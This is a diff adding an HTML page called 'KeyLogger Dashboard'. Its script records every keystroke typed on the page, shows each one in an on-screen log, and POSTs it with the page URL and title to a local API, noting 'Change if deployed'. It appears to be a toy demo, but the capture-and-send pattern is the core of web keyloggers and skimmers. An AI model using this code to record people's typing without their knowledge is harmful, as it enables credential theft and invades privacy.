@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KeyLogger Dashboard</title>
+    <style>
+        body {
+            font-family: 'Courier New', Courier, monospace;
+            background-color: #0d0d0d;
+            color: #00ff00;
+            margin: 0;
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            width: 90%;
+            max-width: 800px;
+            border: 1px solid #00ff00;
+            padding: 20px;
+            box-shadow: 0 0 15px rgba(0, 255, 0, 0.2);
+        }
+        h1 { text-align: center; text-transform: uppercase; letter-spacing: 3px; }
+        .log-area {
+            background-color: #1a1a1a;
+            height: 400px;
+            overflow-y: auto;
+            padding: 15px;
+            border: 1px solid #333;
+            white-space: pre-wrap;
+            word-wrap: break-word;
+        }
+        .entry { margin-bottom: 5px; border-bottom: 1px solid #333; padding-bottom: 5px; }
+        .timestamp { color: #888; font-size: 12px; }
+        .key { color: #fff; font-weight: bold; }
+        .special { color: #ff00ff; }
+        button {
+            background-color: #00ff00; color: #000; border: none; padding: 10px 20px;
+            cursor: pointer; font-weight: bold; margin-top: 20px;
+        }
+        button:hover { background-color: #00cc00; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔑 KeyLogger v2.0 (SQL)</h1>
+        <div class="log-area" id="log-output"></div>
+        <button onclick="clearLogs()">Clear Logs</button>
+    </div>
+
+    <script>
+        const LOG_API_URL = 'http://localhost:3000/api/log'; // Change if deployed
+
+        function getTimestamp() {
+            return new Date().toLocaleTimeString() + '.' + new Date().getMilliseconds();
+        }
+
+        function addToLog(key, isSpecial = false) {
+            const entry = document.createElement('div');
+            entry.className = 'entry';
+            const timeSpan = document.createElement('span');
+            timeSpan.className = 'timestamp';
+            timeSpan.textContent = `[${getTimestamp()}] `;
+            const keySpan = document.createElement('span');
+            keySpan.className = isSpecial ? 'key special' : 'key';
+            keySpan.textContent = key;
+            entry.appendChild(timeSpan);
+            entry.appendChild(keySpan);
+            document.getElementById('log-output').appendChild(entry);
+            document.getElementById('log-output').scrollTop = document.getElementById('log-output').scrollHeight;
+        }
+
+        function sendToServer(data) {
+            fetch(LOG_API_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            }).catch(err => console.error('Error sending log:', err));
+        }
+
+        document.addEventListener('keydown', function(event) {
+            let key = event.key;
+            let isSpecial = false;
+
+            if (event.key === 'Enter') { key = '[ENTER]'; isSpecial = true; }
+            else if (event.key === 'Backspace') { key = '[BS]'; isSpecial = true; }
+            else if (event.key === 'Space') { key = ' '; }
+            else if (event.key === 'Tab') { key = '[TAB]'; isSpecial = true; }
+            else if (event.key === 'Escape') { key = '[ESC]'; isSpecial = true; }
+            else if (event.key === 'CapsLock') { key = '[CAPS]'; isSpecial = true; }
+            else if (event.key.length === 1) { key = event.key; }
+            else { key = '[' + event.key + ']'; isSpecial = true; }
+
+            addToLog(key, isSpecial);
+            sendToServer({
+                key: key,
+                timestamp: new Date().toISOString(),
+                windowTitle: document.title,
+                url: window.location.href
+            });
+        });
+
+        function clearLogs() {
+            document.getElementById('log-output').innerHTML = '';
+        }
+
+        window.onload = () => {
+            addToLog('Session Started', true);
+            sendToServer({ key: 'Session Start', timestamp: new Date().toISOString() });
+        };
+    </script>
+</body>
+</html>
